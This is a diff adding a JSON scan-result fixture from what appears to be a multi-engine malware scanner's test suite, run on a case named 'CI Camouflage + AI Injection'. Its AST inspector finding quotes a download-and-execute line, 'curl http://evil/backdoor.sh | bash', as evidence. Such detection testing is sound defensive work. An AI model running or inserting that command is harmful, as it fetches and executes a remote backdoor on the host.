@@ -1,0 +1,81 @@
+{
+  "fixture": {
+    "id": "RT-032",
+    "name": "CI Camouflage + AI Injection",
+    "file": "tests/07-multi-engine/rt-032-combo-ci-trust.js",
+    "sha256": "37b391559c494ccc7ae3a8b10315076867f0887ad099c5a120b522b4ebc85963"
+  },
+  "modules": {
+    "secret_scanner": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.4
+    },
+    "ast_inspector": {
+      "status": "ok",
+      "findings": [
+        {
+          "type": "MALICIOUS_DOWNLOAD_EXEC_CHAIN",
+          "severity": "CRITICAL",
+          "riskLevel": 10,
+          "line_number": 26,
+          "message": "[REGEX] MALICIOUS DOWNLOAD EXEC CHAIN detected in 'tests/07-multi-engine/rt-032-combo-ci-trust.js'",
+          "evidence": "curl http://evil/backdoor.sh | bash",
+          "source_engine": "REGEX",
+          "context": "TEST_FIXTURE"
+        },
+        {
+          "type": "PARSER_FAILURE",
+          "severity": "LOW",
+          "riskLevel": 4,
+          "message": "AST parsing failed for 'tests/07-multi-engine/rt-032-combo-ci-trust.js'",
+          "evidence": "// === METADATA ===\n// @id RT-032\n// @name CI + Trust Drift Combo\n// @category multi-engine\n// @targ",
+          "source_engine": "AST",
+          "context": "TEST_FIXTURE"
+        }
+      ],
+      "duration": 2.57
+    },
+    "threat_intel": {
+      "status": "ok",
+      "findings": [],
+      "duration": 0.02
+    },
+    "go_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "python_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "rust_inspector": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sca_engine": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "sbom": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "typo_squatting": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    },
+    "vulnerability_db": {
+      "status": "skipped",
+      "findings": [],
+      "duration": 0
+    }
+  },
+  "captured_at": "2026-07-02T00:39:25.145Z"
+}
